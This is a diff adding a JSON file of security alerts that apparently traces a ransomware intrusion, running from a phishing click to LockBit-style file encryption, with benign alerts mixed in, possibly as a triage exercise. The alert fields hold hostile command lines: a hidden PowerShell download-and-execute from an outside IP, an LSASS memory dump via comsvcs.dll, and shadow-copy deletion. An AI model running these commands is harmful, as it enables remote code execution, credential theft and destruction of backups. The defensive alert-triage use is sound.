@@ -1,0 +1,121 @@
+{
+  "alerts": [
+    {
+      "timestamp": "2026-12-22T11:02:00Z",
+      "rule_name": "Program installed by an administrator",
+      "severity": "Low",
+      "user": "CORP\\administrator",
+      "host": "WKS-101.corp.local",
+      "file": "7z2408-x64.exe"
+    },
+    {
+      "timestamp": "2026-12-23T03:41:52Z",
+      "rule_name": "Impossible travel activity",
+      "severity": "High",
+      "user": "m.wong@example-corp.com",
+      "src_ip": "185.220.101.47",
+      "app": "Exchange Online"
+    },
+    {
+      "timestamp": "2026-12-23T03:49:15Z",
+      "rule_name": "New inbox rule moves mail to RSS Feeds",
+      "severity": "Medium",
+      "user": "m.wong@example-corp.com",
+      "rule_details": "subject contains invoice"
+    },
+    {
+      "timestamp": "2026-12-23T08:41:07Z",
+      "rule_name": "User clicked a link in a suspicious email",
+      "severity": "Medium",
+      "user": "CORP\\a.lim",
+      "host": "WKS-044.corp.local",
+      "sender": "billing@login-msoffice365-verify.com",
+      "url": "https://login-msoffice365-verify.com/owa/auth"
+    },
+    {
+      "timestamp": "2026-12-23T08:44:52Z",
+      "rule_name": "Office program started PowerShell",
+      "severity": "High",
+      "user": "CORP\\a.lim",
+      "host": "WKS-044.corp.local",
+      "host_ip": "10.20.4.44",
+      "parent_process": "WINWORD.EXE",
+      "command_line": "powershell.exe -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://45.155.205.233/upd.ps1')\""
+    },
+    {
+      "timestamp": "2026-12-23T08:46:10Z",
+      "rule_name": "Possible C2 beacon to a rare address",
+      "severity": "High",
+      "host": "WKS-044.corp.local",
+      "src_ip": "10.20.4.44",
+      "dest_ip": "179.43.175.22",
+      "dest_port": 443,
+      "count": 48
+    },
+    {
+      "timestamp": "2026-12-23T09:30:33Z",
+      "rule_name": "Suspicious access to LSASS memory",
+      "severity": "High",
+      "user": "CORP\\a.lim",
+      "host": "WKS-044.corp.local",
+      "command_line": "rundll32.exe C:\\windows\\system32\\comsvcs.dll, MiniDump 624 C:\\Users\\Public\\o.dmp full"
+    },
+    {
+      "timestamp": "2026-12-23T10:12:01Z",
+      "rule_name": "Logon with an account not seen on this computer before",
+      "severity": "Medium",
+      "user": "CORP\\svc_backup",
+      "host": "FS01.corp.local",
+      "src_host": "WKS-044",
+      "logon_type": 3
+    },
+    {
+      "timestamp": "2026-12-23T10:40:19Z",
+      "rule_name": "DCSync attack: directory replication request from a workstation",
+      "severity": "Critical",
+      "user": "CORP\\svc_backup",
+      "host": "DC01.corp.local",
+      "src_ip": "10.20.4.44"
+    },
+    {
+      "timestamp": "2026-12-23T12:00:00Z",
+      "rule_name": "Port scan from the internal scanner",
+      "severity": "Informational",
+      "host": "SCAN-01.corp.local",
+      "src_ip": "10.20.9.9"
+    },
+    {
+      "timestamp": "2026-12-23T13:05:44Z",
+      "rule_name": "Large upload to an unusual destination",
+      "severity": "High",
+      "user": "CORP\\svc_backup",
+      "host": "FS01.corp.local",
+      "process": "rclone.exe",
+      "dest_domain": "cdn-syncfiles.top",
+      "bytes_out": "48 GB"
+    },
+    {
+      "timestamp": "2026-12-23T14:20:02Z",
+      "rule_name": "Shadow copies were deleted",
+      "severity": "Critical",
+      "user": "CORP\\svc_backup",
+      "host": "FS01.corp.local",
+      "command_line": "vssadmin delete shadows /all /quiet"
+    },
+    {
+      "timestamp": "2026-12-23T14:22:37Z",
+      "rule_name": "Mass file rename: 4200 files renamed to .lockbit",
+      "severity": "Critical",
+      "user": "CORP\\svc_backup",
+      "host": "FS01.corp.local",
+      "message": "4200 files renamed in 3 minutes"
+    },
+    {
+      "timestamp": "2026-12-23T16:32:10Z",
+      "rule_name": "Account locked out",
+      "severity": "Low",
+      "user": "CORP\\j.tan",
+      "host": "WKS-212.corp.local"
+    }
+  ]
+}
